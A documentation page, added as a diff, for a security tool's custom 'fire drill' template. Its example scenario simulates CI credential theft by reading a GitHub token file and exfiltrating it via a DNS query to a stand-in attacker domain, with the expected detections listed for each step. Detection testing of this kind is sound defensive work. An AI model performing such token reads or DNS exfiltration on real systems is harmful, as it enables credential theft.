@@ -1,0 +1,50 @@
+---
+title: 'Custom Fire Drill Template'
+description: 'Build your own attack simulation'
+icon: 'flask'
+---
+
+## Create Your Own Drill
+
+Use this template to simulate threats specific to your environment.
+
+## Template Structure
+
+```bash
+fire-drills/
+└── my-custom-drill/
+    ├── README.md
+    ├── Makefile
+    ├── scenario.yaml
+    └── exploit.sh
+```
+
+## Example: Credential Theft Drill
+
+```yaml
+# scenario.yaml
+name: "CI Credential Theft"
+description: "Simulate GitHub token exfiltration"
+
+steps:
+  - name: "Access GitHub token"
+    action: "read_file"
+    file: "/home/runner/.github/token"
+    expected_detection: "SensitiveFileAccess"
+
+  - name: "Exfiltrate via DNS"
+    action: "dns_query"
+    domain: "TOKEN.exfil.attacker.com"
+    expected_detection: "DNSExfiltration"
+```
+
+Run it:
+```bash
+garnet drill run scenario.yaml
+```
+
+## Next Steps
+
+<Card title="Share Your Drills" icon="share" href="https://github.com/garnet-labs/fire-drills">
+  Contribute to the community
+</Card>
